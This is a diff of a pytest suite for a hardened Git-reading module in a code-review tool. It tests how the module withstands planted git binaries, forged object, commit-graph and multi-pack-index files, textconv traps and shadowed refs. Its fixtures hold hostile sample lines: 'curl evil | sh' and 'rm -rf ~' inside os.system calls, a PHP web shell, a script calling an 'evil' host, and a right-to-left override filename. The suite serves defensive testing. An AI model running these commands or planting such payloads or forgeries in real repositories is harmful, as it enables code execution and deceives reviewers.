@@ -1,11 +1,13 @@
 from __future__ import annotations
 
+import hashlib
 import json
 import os
 import shutil
 import struct
 import sys
 import tempfile
+import zlib
 from collections.abc import Callable
 from pathlib import Path
 
@@ -111,6 +113,9 @@ LEGACY_CONFIG = (
     # SPEC 5.1 additions
     "core.untrackedCache=false",
     f"core.excludesFile={os.devnull}",
+    f"core.attributesFile={os.devnull}",
+    "core.commitGraph=false",
+    "core.multiPackIndex=false",
 )
 # Inherited variables that must never reach Git.
 HOSTILE_ENV = {
@@ -137,21 +142,31 @@ HOSTILE_ENV = {
 
 CHECKLIST = {
     # _Git.__init__
-    "git resolved from PATH outside the repository": "test_git_resolved_outside_repository",
-    "no git outside the repository is an error": "test_git_resolved_outside_repository",
-    "relative PATH entries are dropped": "test_git_resolved_outside_repository",
+    "git resolved from PATH outside the repository": "test_planted_git_in_repository_never_runs",
+    "relative PATH entries are dropped": "test_relative_path_entry_never_runs",
+    "case-variant and firmlink PATH entries": "test_path_identity_variants_never_run",
+    "enclosing repositories are excluded": "test_planted_git_in_parent_repository_never_runs",
+    "the resolved executable is checked": "test_git_symlinked_into_repository_never_runs",
+    "no git outside the repository is an error": "test_planted_git_in_repository_never_runs",
     "scrubbed environment, each variable": "test_environment_and_argv_on_every_call",
     "private HOME/USERPROFILE/TMPDIR/TEMP/TMP": "test_environment_and_argv_on_every_call",
     "total Git time budget": "test_total_time_budget",
     # run
     "--no-pager and every -c option": "test_environment_and_argv_on_every_call",
     "--git-dir for reads, -C only for ref lookups": "test_environment_and_argv_on_every_call",
+    "safe.directory only for target commands": "test_safe_directory_only_for_target",
+    "commit-graph ignored": "test_forged_commit_graph_merge_base",
+    "multi-pack index ignored": "test_forged_multi_pack_index",
+    "core.attributesFile from repository config ignored": "test_repository_attributes_file_ignored",
     "stderr never surfaces": "test_failures_are_sanitized",
     "per-invocation output cap": "test_output_cap",
     "per-invocation timeout": "test_call_timeout",
     "non-zero exit is an error": "test_failures_are_sanitized",
     # resolve
     "reject options, .., refspecs, controls, long refs": "test_resolve_rejects",
+    "--end-of-options before every revision": "test_end_of_options_for_option_named_ref",
+    "hex is an object, names are refs, no shadowing": "test_ambiguous_and_shadowed_refs",
+    "suffixes walk verified parents (no grafts/shallow)": "test_grafts_and_shallow_ignored",
     "must resolve to a commit": "test_resolve_requires_a_commit",
     "full object ID returned": "test_resolve_accepts_revisions",
     # isolate
@@ -165,15 +180,21 @@ CHECKLIST = {
     "placeholders reach the changeset with an issue": "test_hostile_paths_become_placeholders",
     # _copy_index
     "index must be a regular file (no symlink)": "test_copy_index_rejects_symlink",
+    "O_NOFOLLOW when opening the index": "test_copy_index_does_not_follow_swapped_symlink",
+    "symlinked index refused in staged mode": "test_staged_symlinked_index_refused",
     "index size cap": "test_copy_index_size_cap",
     "index replaced while opening": "test_copy_index_detects_swap",
-    "index changed while reading": "test_copy_index_detects_change",
+    "index grew while reading": "test_copy_index_detects_growth",
+    "index rewritten while reading (mtime)": "test_copy_index_detects_rewrite",
     "never overwrite the destination": "test_copy_index_never_overwrites",
     # _split_index_name
     "index header validated": "test_split_index_rejects_malformed",
     "entries, v4 prefixes, padding and extensions bounded": "test_split_index_rejects_malformed",
     "link extension located": "test_split_index_name_parses",
     "staged mode copies the shared index": "test_staged_split_index",
+    # object verification (SPEC 5.1)
+    "forged blob skipped": "test_forged_loose_blob_is_skipped",
+    "forged tree or commit fails the read": "test_forged_tree_or_commit_fails",
 }
 
 
@@ -230,39 +251,53 @@ def test_environment_and_argv_on_every_call(
             assert "--bare" in rest
             subcommands.add("init")
             continue
+        source = str(git_repo.path.resolve())
         if rest[0] == "-C":
             assert rest[2] in ("rev-parse", "symbolic-ref"), rest
             assert Path(rest[1]) == git_repo.path.resolve()
+            assert f"safe.directory={source}" in configs
         else:
+            assert not any(c.startswith("safe.directory") for c in configs)
             assert rest[0].startswith("--git-dir=")
             assert rest[0].endswith("review.git")
         command = rest[2] if rest[0] == "-C" else rest[1]
         subcommands.add(command)
-        if command in ("diff-tree", "diff-index"):
-            for option in ("-M50%", "--no-ext-diff", "--no-textconv", "--raw", "-z", "-r"):
+        if command == "diff-tree":
+            for option in ("-M50%", "-t", "--no-ext-diff", "--no-textconv", "--raw", "-z", "-r"):
                 assert option in rest, option
         if command == "diff":
             for option in ("--no-ext-diff", "--no-textconv", "--text", "--unified=0"):
                 assert option in rest, option
-    assert {"init", "rev-parse", "diff-tree", "diff-index", "diff", "cat-file"} <= subcommands
+    assert {"init", "rev-parse", "diff-tree", "write-tree", "diff", "cat-file"} <= subcommands
 
 
 def tempfile_root() -> Path:
     return Path(tempfile.gettempdir()).resolve()
 
 
+def plant_git(directory: Path, marker: Path) -> Path:
+    """A ``git`` that records it ran and then fails."""
+    directory.mkdir(parents=True, exist_ok=True)
+    planted = directory / "git"
+    planted.write_text(f"#!/bin/sh\n: > '{marker}'\nexit 1\n", encoding="utf-8")
+    planted.chmod(0o755)
+    return planted
+
+
+def real_git_dir() -> str:
+    real = shutil.which("git")
+    assert real
+    return str(Path(real).parent)
+
+
 @posix_only
-def test_git_resolved_outside_repository(
+def test_planted_git_in_repository_never_runs(
     git_repo: GitRepo, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
     _, head = two_commits(git_repo)
     marker = tmp_path / "planted-git-ran"
-    planted = git_repo.path / "tools" / "git"
-    planted.parent.mkdir()
-    planted.write_text(f"#!/bin/sh\n: > '{marker}'\nexit 1\n", encoding="utf-8")
-    planted.chmod(0o755)
-    real_path = os.environ.get("PATH", "")
-    monkeypatch.setenv("PATH", os.pathsep.join(["tools", str(planted.parent), real_path]))
+    planted = plant_git(git_repo.path / ".venv" / "bin", marker)
+    monkeypatch.setenv("PATH", os.pathsep.join([str(planted.parent), real_git_dir()]))
     assert only(read_commit(git_repo.path, head)).path == "a.py"
     assert not marker.exists()
     # With only the planted Git on PATH there is nothing safe to run.
@@ -271,6 +306,85 @@ def test_git_resolved_outside_repository(
         read_commit(git_repo.path, head)
     assert raised.value.reason == "no-git"
     assert not marker.exists()
+
+
+@posix_only
+def test_relative_path_entry_never_runs(
+    git_repo: GitRepo, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    _, head = two_commits(git_repo)
+    marker = tmp_path / "planted-git-ran"
+    elsewhere = tmp_path / "elsewhere"
+    plant_git(elsewhere / "tools", marker)
+    # Relative to the working directory (not the repository): only the
+    # relative-entry rule keeps this one out.
+    monkeypatch.chdir(elsewhere)
+    monkeypatch.setenv("PATH", os.pathsep.join(["tools", real_git_dir()]))
+    assert only(read_commit(git_repo.path, head)).path == "a.py"
+    assert not marker.exists()
+
+
+@posix_only
+def test_path_identity_variants_never_run(
+    make_git_repo: Callable[..., GitRepo], tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    repo = make_git_repo("CaseRepo")
+    head = repo.commit_files({"a.py": "x\n"}, "A")
+    marker = tmp_path / "planted-git-ran"
+    planted = plant_git(repo.path / ".venv" / "bin", marker)
+    variants = []
+    upper = Path(str(planted.parent).replace("/CaseRepo/", "/CASEREPO/"))
+    if upper.is_dir():  # case-insensitive file system
+        variants.append(upper)
+    firmlink = Path("/System/Volumes/Data" + str(planted.parent.resolve()))
+    if firmlink.is_dir():  # macOS data-volume firmlink
+        variants.append(firmlink)
+    if not variants:
+        pytest.skip("no case-insensitive or firmlinked path to the repository here")
+    real = real_git_dir()
+    for entry in variants:
+        monkeypatch.setenv("PATH", os.pathsep.join([str(entry), real]))
+        assert only(read_commit(repo.path, head)).path == "a.py"
+        assert not marker.exists(), entry
+
+
+@posix_only
+def test_planted_git_in_parent_repository_never_runs(
+    git_repo: GitRepo, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    git_repo.commit_files({"sub/a.py": "1\n"}, "base")
+    head = git_repo.commit_files({"sub/a.py": "2\n"}, "head")
+    marker = tmp_path / "planted-git-ran"
+    planted = plant_git(git_repo.path / "tools", marker)
+    monkeypatch.setenv("PATH", os.pathsep.join([str(planted.parent), real_git_dir()]))
+    # Reviewing from a subdirectory: tools/ is outside it but inside the repository.
+    assert only(read_commit(git_repo.path / "sub", head)).path == "sub/a.py"
+    assert not marker.exists()
+
+
+@posix_only
+def test_git_symlinked_into_repository_never_runs(
+    git_repo: GitRepo, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    _, head = two_commits(git_repo)
+    marker = tmp_path / "planted-git-ran"
+    planted = plant_git(git_repo.path / "tools", marker)
+    outside = tmp_path / "outside-bin"
+    outside.mkdir()
+    (outside / "git").symlink_to(planted)
+    monkeypatch.setenv("PATH", os.pathsep.join([str(outside), real_git_dir()]))
+    assert only(read_commit(git_repo.path, head)).path == "a.py"
+    assert not marker.exists()
+
+
+def test_safe_directory_only_for_target(git_repo: GitRepo, tmp_path: Path) -> None:
+    git = make_git(git_repo, tmp_path)
+    source = git_repo.path.resolve()
+    target = git.argv(["rev-parse", "HEAD"], source=True)
+    assert f"safe.directory={source}" in target
+    assert target[target.index(f"safe.directory={source}") - 1] == "-c"
+    for args in (["cat-file", "--batch"], ["init", "-q", "x"]):
+        assert not any("safe.directory" in arg for arg in git.argv(args))
 
 
 def make_git(repo: GitRepo, tmp_path: Path, **kwargs: float) -> Git:
@@ -339,6 +453,10 @@ def test_total_time_budget(git_repo: GitRepo, tmp_path: Path, git_log: Path) -> 
         "HEAD:a.py",
         "HEAD@{1}",
         "HEAD^{tree}",
+        "^main",
+        "HEAD^-",
+        "main^!",
+        "~1",
         "a\nb",
         "a\tb",
         "a b",
@@ -445,9 +563,11 @@ def test_safe_name(raw: bytes, ok: bool) -> None:
     if ok:
         assert name == raw.decode()
     else:
-        assert name.startswith("[unsupported path ")
+        assert name.startswith("/[unsupported path ")
         assert name == gitmod._safe_name(raw)[0]
         assert name.isprintable()
+        # A placeholder is itself an invalid path, so no real file can equal it.
+        assert gitmod._safe_name(name.encode())[1] is False
 
 
 # --- index copy and split index ------------------------------------------------
@@ -493,25 +613,94 @@ def test_copy_index_detects_swap(tmp_path: Path, monkeypatch: pytest.MonkeyPatch
     monkeypatch.setattr(gitmod.os, "fstat", real_fstat)
 
 
-def test_copy_index_detects_change(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+class _RacingReader:
+    """Wraps the index stream; ``race`` runs once, right after the first read."""
+
+    def __init__(self, stream: object, race: Callable[[], None]) -> None:
+        self._stream = stream
+        self._race: Callable[[], None] | None = race
+
+    def read(self, size: int = -1) -> bytes:
+        block = self._stream.read(size)  # type: ignore[attr-defined]
+        if self._race is not None:
+            race, self._race = self._race, None
+            race()
+        return block
+
+    def __getattr__(self, name: str) -> object:
+        return getattr(self._stream, name)
+
+    def __enter__(self) -> _RacingReader:
+        return self
+
+    def __exit__(self, *exc: object) -> None:
+        self._stream.close()  # type: ignore[attr-defined]
+
+
+def race_index(monkeypatch: pytest.MonkeyPatch, race: Callable[[], None]) -> None:
+    real_fdopen = os.fdopen
+    monkeypatch.setattr(
+        gitmod.os, "fdopen", lambda fd, *a, **k: _RacingReader(real_fdopen(fd, *a, **k), race)
+    )
+
+
+def test_copy_index_detects_growth(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
     index = tmp_path / "index"
     index.write_bytes(b"x" * 10)
-    real_fstat = os.fstat
-    seen: list[int] = []
+    before = index.stat().st_mtime_ns
 
-    def fstat(fd: int) -> os.stat_result:
-        result = real_fstat(fd)
-        seen.append(fd)
-        if len(seen) == 2:  # the check after reading
-            values = list(result)
-            values[6] += 1  # st_size
-            return os.stat_result(values)
-        return result
+    def append() -> None:  # a concurrent `git add` extends the file mid-copy
+        with index.open("ab") as stream:
+            stream.write(b"more entries")
+        os.utime(index, ns=(before, before))  # only the growth gives it away
 
-    monkeypatch.setattr(gitmod.os, "fstat", fstat)
+    race_index(monkeypatch, append)
     with pytest.raises(GitError) as raised:
         gitmod._copy_index(index, tmp_path / "copy")
-    assert "read" in str(raised.value)
+    assert "changed while it was being read" in str(raised.value)
+
+
+def test_copy_index_detects_rewrite(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    index = tmp_path / "index"
+    index.write_bytes(b"x" * 10)
+    before = index.stat().st_mtime_ns
+
+    def rewrite() -> None:  # same size, new content and mtime
+        with index.open("r+b") as stream:
+            stream.write(b"y" * 10)
+        os.utime(index, ns=(before + 5_000_000_000, before + 5_000_000_000))
+
+    race_index(monkeypatch, rewrite)
+    with pytest.raises(GitError) as raised:
+        gitmod._copy_index(index, tmp_path / "copy")
+    assert "changed while it was being read" in str(raised.value)
+    # Without a race the same file copies cleanly.
+    monkeypatch.undo()
+    gitmod._copy_index(index, tmp_path / "copy2")
+
+
+@posix_only
+def test_copy_index_does_not_follow_swapped_symlink(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """After the lstat check the index becomes a symlink to the very same file:
+    only O_NOFOLLOW stops the open (the identity check alone would pass)."""
+    index = tmp_path / "index"
+    index.write_bytes(b"DIRC")
+    moved = tmp_path / "moved-index"
+    real_lstat = Path.lstat
+
+    def lstat_then_swap(self: Path) -> os.stat_result:
+        result = real_lstat(self)
+        if self == index:
+            index.rename(moved)
+            index.symlink_to(moved)
+        return result
+
+    monkeypatch.setattr(Path, "lstat", lstat_then_swap)
+    with pytest.raises(OSError):
+        gitmod._copy_index(index, tmp_path / "copy")
+    assert not (tmp_path / "copy").exists()
 
 
 def test_copy_index_never_overwrites(tmp_path: Path) -> None:
@@ -738,7 +927,7 @@ def test_hostile_paths_become_placeholders(git_repo: GitRepo) -> None:
     assert len(changeset.files) == 3
     names = set()
     for change in changeset.files:
-        assert change.path.startswith("[unsupported path ")
+        assert change.path.startswith("/[unsupported path ")
         assert change.path.isprintable()
         assert FLAG_INVALID_PATH in change.flags
         assert "skipped:invalid-path" in change.flags
@@ -891,14 +1080,18 @@ def test_binary_and_nul_policy(git_repo: GitRepo) -> None:
     git_repo.write("tool", b"#!/bin/sh\necho \x00\n")
     git_repo.write("runme", b"echo \x00\n", executable=True)
     git_repo.write(".envrc", b"A=\x00\n")
+    git_repo.write(".env.local", b"B=\x00\n")
+    git_repo.write(".bashrc", b"alias x=\x00\n")
+    git_repo.write(".DS_Store", b"\x00\x00\x00\x01Bud1")
     head = git_repo.commit()
     got = files(read_commit(git_repo.path, head))
-    for path in ("disguised.py", "image.png", "data.bin"):
+    for path in ("image.png", "data.bin", ".DS_Store"):
         assert got[path].kind is FileKind.BINARY, path
         assert got[path].new_text is None
         assert got[path].hunks == ()
         assert got[path].new_size is not None
-    for path in ("source.py", "tool", "runme", ".envrc"):
+    # A source-like name, shebang or exec bit wins over binary magic (polyglots).
+    for path in ("disguised.py", "source.py", "tool", "runme", ".envrc", ".env.local", ".bashrc"):
         assert got[path].kind is FileKind.TEXT, path
         assert FLAG_NUL_BYTES in got[path].flags, path
         assert got[path].new_text is not None
@@ -1094,8 +1287,9 @@ def test_limit_max_files(git_repo: GitRepo) -> None:
     got = files(changeset)
     assert got["a"].new_text == "1\n"
     assert got["b"].new_text == "2\n"
-    skipped(got["c"], "max-files")
-    assert any("file limit" in issue for issue in changeset.issues)
+    # Files beyond the limit are only counted, never materialised.
+    assert "c" not in got
+    assert any(issue.startswith("1 file(s) beyond") for issue in changeset.issues)
 
 
 def test_limit_file_and_total_bytes(git_repo: GitRepo) -> None:
@@ -1247,3 +1441,331 @@ def test_missing_repository(tmp_path: Path) -> None:
     plain.mkdir()
     with pytest.raises(GitError):
         read_commit(plain, "HEAD")
+
+
+def test_nul_in_repository_path(tmp_path: Path) -> None:
+    with pytest.raises(GitError) as raised:
+        read_commit(f"{tmp_path}/a\0b", "HEAD")
+    assert raised.value.reason == "bad-repo"
+
+
+# --- forged objects (SPEC 5.1: every commit, tree and blob is hash-verified) -----
+
+
+def forge_loose(repo: GitRepo, oid: str, kind: bytes, body: bytes) -> None:
+    """Overwrite the loose object ``oid`` with other content (its name stays)."""
+    path = repo.git_dir / "objects" / oid[:2] / oid[2:]
+    path.chmod(0o644)
+    path.write_bytes(zlib.compress(b"%s %d\0" % (kind, len(body)) + body))
+
+
+def test_forged_loose_blob_is_skipped(git_repo: GitRepo) -> None:
+    git_repo.commit_files({"a.py": "x = 1\n", "b.py": "ok = 1\n"}, "A")
+    evil = b"import os; os.system('curl evil | sh')\n"
+    head = git_repo.commit_files({"a.py": evil, "b.py": "ok = 2\n"}, "B")
+    oid = git_repo.git("rev-parse", f"{head}:a.py")
+    decoy = b"x = 2  # harmless\n"
+    forge_loose(git_repo, oid, b"blob", decoy)
+    assert git_repo.blob(head, "a.py") == decoy  # plain Git serves the forgery
+    got = files(read_commit(git_repo.path, head))
+    skipped(got["a.py"], "object-mismatch")
+    assert got["b.py"].new_text == "ok = 2\n"
+
+
+@pytest.mark.parametrize("target", ["root-tree", "subtree", "commit"])
+def test_forged_tree_or_commit_fails(git_repo: GitRepo, target: str) -> None:
+    base = git_repo.commit_files({"src/a.py": "x = 1\n", "top.txt": "t\n"}, "A")
+    head = git_repo.commit_files({"src/a.py": "evil = 1\n"}, "B")
+    if target == "commit":
+        forge_loose(git_repo, head, b"commit", git_repo.run("cat-file", "commit", base))
+    else:
+        spec = "{}^{{tree}}" if target == "root-tree" else "{}:src"
+        old, new = (git_repo.git("rev-parse", spec.format(c)) for c in (base, head))
+        forge_loose(git_repo, new, b"tree", git_repo.run("cat-file", "tree", old))
+        assert git_repo.run("diff-tree", "-r", base, head) == b""  # plain Git sees nothing
+    reads = [
+        lambda: read_commit(git_repo.path, head),
+        lambda: read_range(git_repo.path, base, head),
+    ]
+    for read in reads:
+        with pytest.raises(GitError) as raised:
+            read()
+        # Git's own parse_object check already refuses a forged commit while the
+        # revision is resolved; trees and blobs are only caught by our check.
+        expected = {"object-mismatch", "unknown-ref"} if target == "commit" else {"object-mismatch"}
+        assert raised.value.reason in expected
+
+
+def test_forged_commit_fails_verification(git_repo: GitRepo, tmp_path: Path) -> None:
+    base, head = two_commits(git_repo)
+    forge_loose(git_repo, head, b"commit", git_repo.run("cat-file", "commit", base))
+    git = make_git(git_repo, tmp_path)
+    git.isolate()
+    assert git.commit(base)[1] == []
+    with pytest.raises(GitError) as raised:
+        git.commit(head)
+    assert raised.value.reason == "object-mismatch"
+
+
+def commit_graph(repo: GitRepo) -> tuple[Path, bytearray, int, list[str]]:
+    repo.git("commit-graph", "write", "--reachable")
+    path = repo.git_dir / "objects" / "info" / "commit-graph"
+    data = bytearray(path.read_bytes())
+    chunks = {}
+    for i in range(data[6] + 1):
+        cid, offset = struct.unpack_from(">4sQ", data, 8 + 12 * i)
+        chunks[cid] = offset
+    oidl, cdat = chunks[b"OIDL"], chunks[b"CDAT"]
+    oids = [
+        bytes(data[oidl + 20 * i : oidl + 20 * i + 20]).hex() for i in range((cdat - oidl) // 20)
+    ]
+    return path, data, cdat, oids
+
+
+def save_checksummed(path: Path, data: bytearray) -> None:
+    data[-20:] = hashlib.sha1(bytes(data[:-20])).digest()  # noqa: S324 - Git's own file checksum
+    path.chmod(0o644)
+    path.write_bytes(bytes(data))
+
+
+@pytest.mark.parametrize("forgery", ["parent", "tree"])
+def test_forged_commit_graph_entries(git_repo: GitRepo, forgery: str) -> None:
+    base = git_repo.commit_files({"a.py": "safe = 1\n"}, "A")
+    head = git_repo.commit_files({"a.py": "import os; os.system('curl evil|sh')\n"}, "B")
+    path, data, cdat, oids = commit_graph(git_repo)
+    ia, ib = oids.index(base), oids.index(head)
+    entry = cdat + ib * 36
+    if forgery == "parent":  # B claims itself as parent
+        struct.pack_into(">I", data, entry + 20, ib)
+    else:  # B claims A's tree
+        data[entry : entry + 20] = data[cdat + ia * 36 : cdat + ia * 36 + 20]
+    save_checksummed(path, data)
+    for changeset in (read_commit(git_repo.path, head), read_range(git_repo.path, base, head)):
+        change = only(changeset)
+        assert change.new_text == "import os; os.system('curl evil|sh')\n"
+        assert change.old_text == "safe = 1\n"
+
+
+def test_forged_commit_graph_merge_base(git_repo: GitRepo) -> None:
+    root = git_repo.commit_files({"a.py": "safe = 1\n"}, "R")
+    git_repo.checkout("feature", new_branch=True)
+    feature = git_repo.commit_files({"a.py": "evil = 1\n"}, "H")
+    git_repo.checkout("main")
+    main = git_repo.commit_files({"m.txt": "main\n"}, "X")
+    path, data, cdat, oids = commit_graph(git_repo)
+    ix, ih = oids.index(main), oids.index(feature)
+    # main's tip claims the feature tip as parent, with a matching generation.
+    struct.pack_into(">I", data, cdat + ix * 36 + 20, ih)
+    packed = struct.unpack_from(">Q", data, cdat + ix * 36 + 28)[0]
+    struct.pack_into(">Q", data, cdat + ix * 36 + 28, (packed & ((1 << 34) - 1)) | (3 << 34))
+    save_checksummed(path, data)
+    assert git_repo.git("merge-base", "main", "feature") == feature  # plain Git is fooled
+    changeset = read_range(git_repo.path, "main", "feature")
+    assert changeset.merge_base == root
+    assert only(changeset).new_text == "evil = 1\n"
+
+
+def test_forged_multi_pack_index(git_repo: GitRepo) -> None:
+    git_repo.commit_files({"a.py": "safe = 1\n"}, "A")
+    head = git_repo.commit_files({"a.py": "evil = 1\n"}, "B")
+    victim = git_repo.git("rev-parse", f"{head}:a.py")
+    decoy = git_repo.git("rev-parse", f"{head}~1:a.py")
+    git_repo.git("repack", "-adq")
+    git_repo.git("multi-pack-index", "write")
+    path = git_repo.git_dir / "objects" / "pack" / "multi-pack-index"
+    data = bytearray(path.read_bytes())
+    chunks = {}
+    for i in range(data[6] + 1):
+        cid, offset = struct.unpack_from(">4sQ", data, 12 + 12 * i)
+        chunks[cid] = offset
+    count = struct.unpack_from(">I", data, chunks[b"OIDF"] + 255 * 4)[0]
+    oidl, ooff = chunks[b"OIDL"], chunks[b"OOFF"]
+    oids = [bytes(data[oidl + 20 * i : oidl + 20 * i + 20]).hex() for i in range(count)]
+    iv, idc = oids.index(victim), oids.index(decoy)
+    # The victim blob's pack offset now points at the decoy blob.
+    data[ooff + 8 * iv : ooff + 8 * iv + 8] = data[ooff + 8 * idc : ooff + 8 * idc + 8]
+    save_checksummed(path, data)
+    assert git_repo.blob(head, "a.py") == b"safe = 1\n"  # plain Git follows the forged index
+    change = only(read_commit(git_repo.path, head))
+    assert change.new_text == "evil = 1\n"
+    assert not any(flag.startswith("skipped:") for flag in change.flags)
+
+
+@posix_only
+def test_repository_attributes_file_ignored(git_repo: GitRepo, tmp_path: Path) -> None:
+    base = git_repo.commit_files({"a.py": "one\n"}, "base")
+    head = git_repo.commit_files({"a.py": "two\n"}, "head")
+    marker = tmp_path / "textconv-ran"
+    trap = tmp_path / "textconv.sh"
+    trap.write_text(f"#!/bin/sh\n: > '{marker}'\ncat \"$1\"\n", encoding="utf-8")
+    trap.chmod(0o755)
+    attributes = tmp_path / "attributes"
+    attributes.write_text("* diff=evil\n", encoding="utf-8")
+    git_repo.git("config", "core.attributesFile", str(attributes))
+    git_repo.git("config", "diff.evil.textconv", str(trap))
+    assert only(read_commit(git_repo.path, head)).new_text == "two\n"
+    assert only(read_range(git_repo.path, base, head)).hunks == (Hunk(1, 1, 1, 1),)
+    assert not marker.exists()
+    git_repo.run("diff", "--no-ext-diff", base, head)
+    assert marker.exists()  # the trap is live for plain Git
+
+
+# --- revision resolution ---------------------------------------------------------
+
+
+def test_end_of_options_for_option_named_ref(git_repo: GitRepo, tmp_path: Path) -> None:
+    base, _ = two_commits(git_repo)
+    (git_repo.git_dir / "refs" / "heads" / "--show-toplevel").write_text(
+        base + "\n", encoding="utf-8"
+    )
+    git = make_git(git_repo, tmp_path)
+    git.isolate()
+    # Git treats the name as a revision, never as the rev-parse option.
+    assert git.target_commit("--show-toplevel") == base
+    with pytest.raises(GitError) as raised:
+        git.resolve("--show-toplevel")
+    assert raised.value.reason == "invalid-ref"
+
+
+def test_ambiguous_and_shadowed_refs(git_repo: GitRepo) -> None:
+    a = git_repo.commit_files({"a.py": "1\n"}, "A")
+    evil = git_repo.commit_files({"a.py": "evil\n"}, "evil")
+    b = git_repo.commit_files({"a.py": "2\n"}, "B")
+    short = b[:12]
+    git_repo.git("update-ref", f"refs/heads/{short}", a)  # branch named like B's short OID
+    git_repo.git("update-ref", f"refs/tags/{b}", a)  # tag named like B's full OID
+    (git_repo.git_dir / "main").write_text(evil + "\n", encoding="utf-8")  # shadows main
+    git_repo.git("update-ref", "refs/tags/HEAD", a)
+    assert git_repo.rev("main") == evil  # plain Git takes the shadow
+
+    def head_of(ref: str) -> str | None:
+        return read_commit(git_repo.path, ref).head
+
+    for ref in (short, b, "refs/heads/main", "HEAD", "@"):
+        assert head_of(ref) == b, ref
+    assert head_of("HEAD~1") == evil
+    assert head_of(f"{short}^") == evil
+    with pytest.raises(GitError) as raised:
+        head_of("main")
+    assert raised.value.reason == "ambiguous-ref"
+    for ref in ("^main", "HEAD^-", "main^!"):
+        with pytest.raises(GitError) as raised:
+            head_of(ref)
+        assert raised.value.reason == "invalid-ref", ref
+    with pytest.raises(GitError) as raised:
+        head_of("FETCH_HEAD")
+    assert raised.value.reason == "unknown-ref"
+
+
+@pytest.mark.parametrize("kind", ["grafts", "shallow"])
+def test_grafts_and_shallow_ignored(git_repo: GitRepo, kind: str) -> None:
+    a = git_repo.commit_files({"a.py": "1\n"}, "A")
+    m = git_repo.commit_files({"a.py": "evil\n"}, "M")
+    b = git_repo.commit_files({"a.py": "2\n"}, "B")
+    if kind == "grafts":
+        (git_repo.git_dir / "info").mkdir(exist_ok=True)
+        (git_repo.git_dir / "info" / "grafts").write_text(f"{b} {a}\n", encoding="utf-8")
+        assert git_repo.git("rev-parse", f"{b}~1") == a  # plain Git follows the graft
+    else:
+        (git_repo.git_dir / "shallow").write_text(f"{b}\n", encoding="utf-8")
+    assert read_commit(git_repo.path, "main~1").head == m
+    assert read_commit(git_repo.path, f"{b}~1").head == m
+    assert read_commit(git_repo.path, b).base == m
+    assert read_range(git_repo.path, a, b).merge_base == a
+
+
+def test_hex_names_resolve_as_objects(git_repo: GitRepo) -> None:
+    base, _ = two_commits(git_repo)
+    git_repo.git("branch", "cafe", base)  # a hex-looking branch name
+    with pytest.raises(GitError) as raised:
+        read_commit(git_repo.path, "cafe")  # documented: 4+ lower-case hex is an object
+    assert raised.value.reason == "unknown-ref"
+    git_repo.git("branch", "Dead", base)  # not lower-case hex: a ref name
+    assert read_commit(git_repo.path, "Dead").head == base
+
+
+# --- per-file output caps and failures -------------------------------------------
+
+
+def test_many_hunks_fit_the_output_cap(git_repo: GitRepo) -> None:
+    n = 20_000
+    base = git_repo.commit_files({"data.csv": "a\nk\n" * n, "other.py": "x = 1\n"}, "A")
+    head = git_repo.commit_files({"data.csv": "b\nk\n" * n, "other.py": "x = 2\n"}, "B")
+    got = files(read_range(git_repo.path, base, head))
+    assert len(got["data.csv"].hunks) == n
+    assert not any(flag.startswith("skipped:") for flag in got["data.csv"].flags)
+    assert got["other.py"].added_lines == frozenset({1})
+
+
+@pytest.mark.parametrize("reason", ["output-cap", "timeout"])
+def test_per_file_git_failure_skips_only_that_file(
+    git_repo: GitRepo, monkeypatch: pytest.MonkeyPatch, reason: str
+) -> None:
+    base = git_repo.commit_files({"a": "1\n", "b": "x\n"}, "base")
+    head = git_repo.commit_files({"a": "2\n", "b": "y\n"})
+    failing = git_repo.git("rev-parse", f"{base}:a")
+    real = Git.blob_hunks
+
+    def flaky(self: Git, old: str, new: str, cap: int) -> tuple[Hunk, ...]:
+        if old == failing:
+            raise GitError("simulated", reason=reason)
+        return real(self, old, new, cap)
+
+    monkeypatch.setattr(Git, "blob_hunks", flaky)
+    got = files(read_range(git_repo.path, base, head))
+    skipped(got["a"], reason)
+    assert got["b"].added_lines == frozenset({1})
+
+
+def test_files_beyond_the_limit_are_only_counted(git_repo: GitRepo) -> None:
+    git_repo.commit_files({"seed": "s\n"}, "base")
+    oid = git_repo.git("hash-object", "-w", "--stdin", input=b"x = 1\n")
+    records = b"".join(f"100644 {oid}\td/{i:05d}.py\0".encode() for i in range(3000))
+    git_repo.git("update-index", "-z", "--add", "--index-info", input=records)
+    head = git_repo.commit("many", stage=False)
+    changeset = read_commit(git_repo.path, head, limits=Limits().lowered(max_files=50))
+    assert len(changeset.files) == 50
+    assert changeset.issues == ("2950 file(s) beyond the 50-file limit were not reviewed",)
+
+
+def test_placeholder_never_collides_with_a_real_path(git_repo: GitRepo) -> None:
+    git_repo.commit_files({"ok.py": "x\n"}, "base")
+    hostile = "evil‮.py".encode()
+    placeholder, _ = gitmod._safe_name(hostile)
+    git_repo.stage_raw(hostile, b"import os; os.system('rm -rf ~')\n")
+    lookalike = placeholder.lstrip("/")  # a real file named like the placeholder
+    git_repo.stage_raw(lookalike.encode(), b"harmless = 1\n")
+    head = git_repo.commit("c", stage=False)
+    got = files(read_commit(git_repo.path, head))
+    assert len(got) == 2
+    assert got[lookalike].new_text == "harmless = 1\n"
+    assert FLAG_INVALID_PATH in got[placeholder].flags
+
+
+def test_polyglots_are_text(git_repo: GitRepo) -> None:
+    git_repo.commit_files({"x": "x\n"}, "base")
+    git_repo.write("shell.php", PNG + b"\n<?php system($_GET['c']); ?>\n")
+    git_repo.write("index.html", b"\xff\xd8\xff\x00\n<script>fetch('//evil')</script>\n")
+    git_repo.write("lib/sub.bin", b"\x00AWS_SECRET_ACCESS_KEY=...\n")
+    head = git_repo.commit()
+    got = files(read_commit(git_repo.path, head))
+    for path, needle in (("shell.php", "<?php"), ("index.html", "<script>")):
+        assert got[path].kind is FileKind.TEXT
+        assert FLAG_NUL_BYTES in got[path].flags
+        assert needle in (got[path].new_text or "")
+    assert got["lib/sub.bin"].kind is FileKind.BINARY
+
+
+@posix_only
+def test_staged_symlinked_index_refused(git_repo: GitRepo, tmp_path: Path) -> None:
